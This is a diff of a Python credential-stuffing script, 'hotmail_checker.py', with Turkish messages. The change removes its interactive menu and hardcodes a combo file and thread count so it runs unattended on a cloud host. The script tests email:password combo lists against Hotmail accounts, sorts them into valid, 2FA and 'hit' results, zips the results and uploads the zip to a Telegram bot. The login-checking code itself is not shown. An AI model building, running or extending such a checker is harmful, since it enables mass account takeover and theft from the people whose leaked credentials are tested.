@@ -1,7 +1,5 @@
-# hotmail_checker.py — Pydroid 3 uyumlu CLI + Telegram bot
+# hotmail_checker.py — Railway / CLI uyumlu
 # xensar
-import json
-import os
 import random
 import re
 import shutil
@@ -16,8 +14,14 @@ from urllib.parse import quote, unquote
 
 import requests
 
-RESULTS_PATH = Path.home() / "octohit"
-ZIP_PATH = Path.home() / "octohit_zips"
+# ---- AYARLAR ----
+COMBO_FILE = "combos.txt"
+THREADS = 10
+KEYWORDS = ""
+# -----------------
+
+RESULTS_PATH = Path("/tmp/octohit")
+ZIP_PATH = Path("/tmp/octohit_zips")
 LOCK = threading.Lock()
 COUNTERS = {"valid": 0, "bad": 0, "error": 0, "hit": 0, "2fa": 0, "done": 0, "total": 0}
 T_START = time.time()
@@ -45,7 +49,6 @@ class C:
     RED = "\033[91m"
     GRN = "\033[92m"
     YEL = "\033[93m"
-    BLU = "\033[94m"
     MAG = "\033[95m"
     CYN = "\033[96m"
     GRY = "\033[90m"
@@ -725,23 +728,8 @@ def make_zip():
     return zip_file
 
 
-def show_menu(combo_paths, threads, keywords):
-    print(f"{C.DIM}────────────────────────────────────────{C.R}")
-    combo_disp = ", ".join(combo_paths) if combo_paths else ""
-    kw_disp = keywords if keywords else ""
-    print(f"  {C.GRN}[1]{C.R} Combo dosyası(ları)  {C.DIM}{combo_disp}{C.R}")
-    print(f"  {C.GRN}[2]{C.R} Thread               {C.DIM}{threads}{C.R}")
-    print(f"  {C.GRN}[3]{C.R} Keyword              {C.DIM}{kw_disp}{C.R}")
-    print(f"  {C.MAG}[4]{C.R} Başlat")
-    print(f"  {C.GRY}[0]{C.R} Çık")
-    print(f"{C.DIM}────────────────────────────────────────{C.R}")
-
-
 def main():
     global T_START, TG_STATUS_MSG_ID
-    combo_paths = []
-    threads = 8
-    keywords = ""
 
     banner()
 
@@ -753,127 +741,71 @@ def main():
         else:
             print(f"{C.RED}✗ telegram: {info}{C.R}")
 
-    while True:
-        show_menu(combo_paths, threads, keywords)
-        choice = input(f"{C.CYN}seçim ▸ {C.R}").strip()
+    combos = load_combos(COMBO_FILE)
+    if not combos:
+        log(f"{C.RED}combo yok: {COMBO_FILE}{C.R}")
+        sys.exit(1)
 
-        if choice == "0":
-            print(f"{C.GRY}çıkılıyor...{C.R}")
-            sys.exit(0)
+    COUNTERS.update({"valid": 0, "bad": 0, "error": 0, "hit": 0, "2fa": 0, "done": 0, "total": len(combos)})
+    HIT_LIST.clear()
+    TWOFA_LIST.clear()
+    VALID_LIST.clear()
+    STOP_FLAG.clear()
+    RUNNING.set()
+    T_START = time.time()
 
-        elif choice == "1":
-            raw = input(f"{C.CYN}combo yolu (virgülle birden fazla) ▸ {C.R}").strip().strip('"').strip("'")
-            if not raw:
-                continue
-            parts = [p.strip().strip('"').strip("'") for p in raw.split(",") if p.strip()]
-            valid = []
-            for p in parts:
-                if Path(p).exists():
-                    valid.append(p)
-                else:
-                    print(f"{C.RED}dosya yok: {p}{C.R}")
-            if valid:
-                combo_paths = valid
-                print(f"{C.GRN}✓ {len(combo_paths)} dosya{C.R}")
+    print()
+    log(f"{C.B}başlıyor{C.R} — {len(combos)} combo · {THREADS} thread · xensar", C.CYN)
+    log(f"çıktı: {RESULTS_PATH}", C.DIM)
+    if KEYWORDS:
+        log(f"kelimeler: {KEYWORDS}", C.DIM)
+    print()
 
-        elif choice == "2":
-            raw = input(f"{C.CYN}thread (1-30, boş=8) ▸ {C.R}").strip()
-            if raw == "":
-                threads = 8
-            else:
-                try:
-                    threads = max(1, min(30, int(raw)))
-                except ValueError:
-                    threads = 8
-            print(f"{C.GRN}✓ thread: {threads}{C.R}")
-
-        elif choice == "3":
-            keywords = input(f"{C.CYN}keyword (virgülle, boş=yok) ▸ {C.R}").strip()
-            if keywords:
-                print(f"{C.GRN}✓ {keywords}{C.R}")
-
-        elif choice == "4":
-            if not combo_paths:
-                print(f"{C.RED}önce combo dosyası seç (1){C.R}")
-                continue
-
-            all_lists = [load_combos(p) for p in combo_paths]
-            total_raw = sum(len(l) for l in all_lists)
-            combos = dedup_combos(all_lists)
-            dup_count = total_raw - len(combos)
-
-            if not combos:
-                print(f"{C.RED}geçerli combo yok{C.R}")
-                continue
-
-            COUNTERS.update({"valid": 0, "bad": 0, "error": 0, "hit": 0, "2fa": 0, "done": 0, "total": len(combos)})
-            HIT_LIST.clear()
-            TWOFA_LIST.clear()
-            VALID_LIST.clear()
-            STOP_FLAG.clear()
-            RUNNING.set()
-            T_START = time.time()
-
-            print()
-            log(f"{C.B}başlıyor{C.R} — {len(combos)} combo · {threads} thread · xensar", C.CYN)
-            if dup_count > 0:
-                log(f"dedup: {dup_count} tekrar silindi", C.DIM)
-            log(f"çıktı: {RESULTS_PATH}", C.DIM)
-            if keywords:
-                log(f"kelimeler: {keywords}", C.DIM)
-            print()
-
-            if tg_enabled():
-                r = tg_send(status_text())
-                if r and r.get("ok"):
-                    TG_STATUS_MSG_ID = r["result"]["message_id"]
-                    threading.Thread(target=status_update_loop, daemon=True).start()
-                else:
-                    TG_STATUS_MSG_ID = None
-
-            with ThreadPoolExecutor(max_workers=threads) as pool:
-                futs = [pool.submit(worker, e, p, keywords) for e, p in combos]
-                for _ in as_completed(futs):
-                    pass
-
-            RUNNING.clear()
-
-            print("\n")
-            elapsed = int(time.time() - T_START)
-            mm, ss = divmod(elapsed, 60)
-            reason = "Durduruldu" if STOP_FLAG.is_set() else "Bitti"
-            log(
-                f"{C.B}{reason}{C.R} — {C.GRN}valid:{COUNTERS['valid']}{C.R} "
-                f"{C.RED}bad:{COUNTERS['bad']}{C.R} "
-                f"{C.CYN}2fa:{COUNTERS['2fa']}{C.R} "
-                f"{C.MAG}hit:{COUNTERS['hit']}{C.R} "
-                f"{C.YEL}error:{COUNTERS['error']}{C.R} "
-                f"{C.DIM}({mm:02d}:{ss:02d}){C.R}",
-                C.CYN,
-            )
-            log(f"sonuçlar: {RESULTS_PATH}", C.DIM)
-
-            if tg_enabled():
-                if TG_STATUS_MSG_ID:
-                    tg_edit(TG_STATUS_MSG_ID, status_text_done(reason))
-                else:
-                    tg_send(status_text_done(reason))
-
-                zf = make_zip()
-                if zf:
-                    tg_send_doc(
-                        zf,
-                        caption=f"📦 <b>{reason}</b>\nvalid:{COUNTERS['valid']} · 2fa:{COUNTERS['2fa']} · hit:{COUNTERS['hit']}\nxensar",
-                    )
-                    log(f"zip gönderildi: {zf.name}", C.GRN)
-                else:
-                    tg_send("📦 Sonuç yok — zip oluşturulmadı")
-
-            print()
-            input(f"{C.DIM}Enter — menüye dön{C.R}")
-
+    if tg_enabled():
+        r = tg_send(status_text())
+        if r and r.get("ok"):
+            TG_STATUS_MSG_ID = r["result"]["message_id"]
+            threading.Thread(target=status_update_loop, daemon=True).start()
         else:
-            print(f"{C.RED}geçersiz seçim{C.R}")
+            TG_STATUS_MSG_ID = None
+
+    with ThreadPoolExecutor(max_workers=THREADS) as pool:
+        futs = [pool.submit(worker, e, p, KEYWORDS) for e, p in combos]
+        for _ in as_completed(futs):
+            pass
+
+    RUNNING.clear()
+
+    print("\n")
+    elapsed = int(time.time() - T_START)
+    mm, ss = divmod(elapsed, 60)
+    reason = "Durduruldu" if STOP_FLAG.is_set() else "Bitti"
+    log(
+        f"{C.B}{reason}{C.R} — {C.GRN}valid:{COUNTERS['valid']}{C.R} "
+        f"{C.RED}bad:{COUNTERS['bad']}{C.R} "
+        f"{C.CYN}2fa:{COUNTERS['2fa']}{C.R} "
+        f"{C.MAG}hit:{COUNTERS['hit']}{C.R} "
+        f"{C.YEL}error:{COUNTERS['error']}{C.R} "
+        f"{C.DIM}({mm:02d}:{ss:02d}){C.R}",
+        C.CYN,
+    )
+    log(f"sonuçlar: {RESULTS_PATH}", C.DIM)
+
+    if tg_enabled():
+        if TG_STATUS_MSG_ID:
+            tg_edit(TG_STATUS_MSG_ID, status_text_done(reason))
+        else:
+            tg_send(status_text_done(reason))
+
+        zf = make_zip()
+        if zf:
+            tg_send_doc(
+                zf,
+                caption=f"📦 <b>{reason}</b>\nvalid:{COUNTERS['valid']} · 2fa:{COUNTERS['2fa']} · hit:{COUNTERS['hit']}\nxensar",
+            )
+            log(f"zip gönderildi: {zf.name}", C.GRN)
+        else:
+            tg_send("📦 Sonuç yok — zip oluşturulmadı")
 
 
 if __name__ == "__main__":
